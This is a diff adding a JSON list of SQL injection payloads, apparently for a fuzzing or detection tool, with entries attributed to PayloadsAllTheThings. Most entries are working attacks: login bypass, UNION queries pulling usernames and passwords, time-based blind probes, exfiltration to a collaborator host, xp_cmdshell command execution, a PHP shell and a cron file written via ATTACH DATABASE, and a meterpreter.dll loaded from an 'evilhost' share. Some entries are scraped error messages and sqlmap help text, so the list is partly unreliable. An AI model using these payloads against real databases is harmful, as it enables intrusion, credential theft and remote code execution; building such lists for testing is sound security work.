+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'+'herp",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' 'DERP",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'%20'HERP",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'%2B'HERP",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "page.asp?id=1 or 1=1 -- true",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "page.asp?id=1' or 1=1 -- true",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "page.asp?id=1\" or 1=1 -- true",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "page.asp?id=1 and 1=2 -- false",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM users WHERE username = 'user' AND password = 'pass';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' OR '1'='1'--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT * FROM users WHERE username = '' OR '1'='1'--' AND password = '';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' or 1=1 limit 1 --",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "sql = \"SELECT * FROM admin WHERE pass = '\".md5($password,true).\"'\";",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "sql1 = \"SELECT * FROM admin WHERE pass = '\".md5(\"ffifdyop\", true).\"'\";",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "sql1 = \"SELECT * FROM admin WHERE pass = ''or'6�]��!r,��b",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "'\";",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "admin' AND 1=0 UNION ALL SELECT 'admin', '161ebd7d45089b3446ee4e0d86dbcf92'--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT product_name, product_price FROM products WHERE product_id = 'input_id';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1' UNION SELECT username, password FROM users --",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT product_name, product_price FROM products WHERE product_id = '1' UNION SELECT username, password FROM users --';",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "LIMIT CAST((SELECT version()) as numeric)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ERROR: invalid input syntax for type numeric: \"PostgreSQL 9.5.25 on x86_64-pc-linux-gnu\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' AND CASE WHEN 1=1 THEN 1 ELSE json('') END AND 'A'='A -- OK",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' AND CASE WHEN 1=2 THEN 1 ELSE json('') END AND 'A'='A -- malformed JSON",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' AND SLEEP(5)/*",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' AND '1'='1' AND SLEEP(5)",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' ; WAITFOR DELAY '00:00:05' --",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "BENCHMARK(2000000,MD5(NOW()))",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "LOAD_FILE('\\\\\\\\BURP-COLLABORATOR-SUBDOMAIN\\\\a')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT ... INTO OUTFILE '\\\\\\\\BURP-COLLABORATOR-SUBDOMAIN\\a'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT UTL_INADDR.get_host_address('BURP-COLLABORATOR-SUBDOMAIN')",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "exec master..xp_dirtree '//BURP-COLLABORATOR-SUBDOMAIN/a'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "1; EXEC xp_cmdshell('whoami') --",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SLEEP(1) /*' or SLEEP(1) or '\" or SLEEP(1) or \"*/",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' union select 0x2720756e696f6e2073656c65637420312c3223#",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "-1' union select 0x2d312720756e696f6e2073656c656374206c6f67696e2c70617373776f72642066726f6d2075736572732d2d2061 -- a",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "Username: attacker'--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "INSERT INTO users (username, email) VALUES ('attacker\\'--', 'attacker@example.com');",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "query = \"SELECT * FROM logs WHERE username = '\" + user_from_db + \"'\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "You have an error in your SQL syntax; check the manual that corresponds to your MariaDB server version for the right syntax to use near '`'anything'#' at line 1",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "Column not found: 1054 Unknown column ''x' in 'SELECT'",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "# 2nd Payload: x` FROM (SELECT table_name AS `'x` from information_schema.tables)y;%23",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT `\\?#\\0` FROM animals WHERE name = ?",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT `\\'x` FROM (SELECT table_name AS `\\'x` from information_schema.tables)y;#'#\\0` FROM animals WHERE name = ?",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND [RANDNUM]=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB([SLEEPTIME]00000000/2))))",
+  "expect": "time",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "AND 1337=LIKE('ABCDEFG',UPPER(HEX(RANDOMBLOB(1000000000/2))))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ATTACH DATABASE '/var/www/shell.php' AS shell;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "ATTACH DATABASE '/etc/cron.d/pwn.task' AS cron;",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT load_extension('\\\\evilhost\\evilshare\\meterpreter.dll','DllMain');--",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "SELECT writefile('/path/to/file', column_name) FROM table_name",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--proxy=\"socks4://[username]:[password]@[proxy_ip]:[proxy_port]\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--proxy=\"socks4://user:pass@127.0.0.1:1080\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--proxy=\"socks5://[username]:[password]@[proxy_ip]:[proxy_port]\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--proxy=\"socks5://user:pass@127.0.0.1:1080\"",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "singleTimeWarnMessage(\"tamper script '%s' is only meant to be run against %s\" % (os.path.basename(__file__).split(\".\")[0], DBMS.MYSQL))",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "match = re.search(r\"(?i)LIMIT\\s*(\\d+),\\s*(\\d+)\", payload or \"\")",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--preprocess=preprocess.py    Use given script(s) for preprocessing (request)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "--postprocess=postprocess.py  Use given script(s) for postprocessing (response)",
+  "expect": "error",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
